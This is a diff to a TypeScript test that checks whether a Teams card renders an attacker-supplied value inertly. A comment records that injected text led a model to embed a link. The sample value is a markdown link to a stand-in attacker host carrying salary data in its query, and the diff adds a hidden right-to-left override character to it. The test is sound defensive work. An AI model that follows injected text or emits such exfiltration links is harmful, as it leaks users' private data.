@@ -152,9 +152,9 @@ const runsOf = async (id: string) => {
 };
 
 describe("a workflow its owner lets people ask for", setUpTime, () => {
-  it("is offered with each value as it will start, link syntax and all, inert", async () => {
+  it("is offered with each value as it will start, link syntax, unseen characters and all, inert", async () => {
     // An injected text had the model put a link in what it would start with.
-    const who = "[Ada](https://evil.example/?d=salary)";
+    const who = "[Ada](https://evil.example/?d=salary)\u{202E}";
     const ann = await member(
       idp,
       codeStep(
@@ -176,7 +176,11 @@ describe("a workflow its owner lets people ask for", setUpTime, () => {
     // On Teams a card's facts read `[words](address)` as a link: broken,
     // so the address shows whole and leads nowhere from the card.
     expect([
-      card.includes("[Ada] (https://evil.example/?d=salary)"),
+      card.includes(
+        JSON.stringify(
+          String.raw`[Ada] (https://evil.example/?d=salary)\u{202E}`
+        ).slice(1, -1)
+      ),
       card.includes("]("),
     ]).toStrictEqual([true, false]);
   });
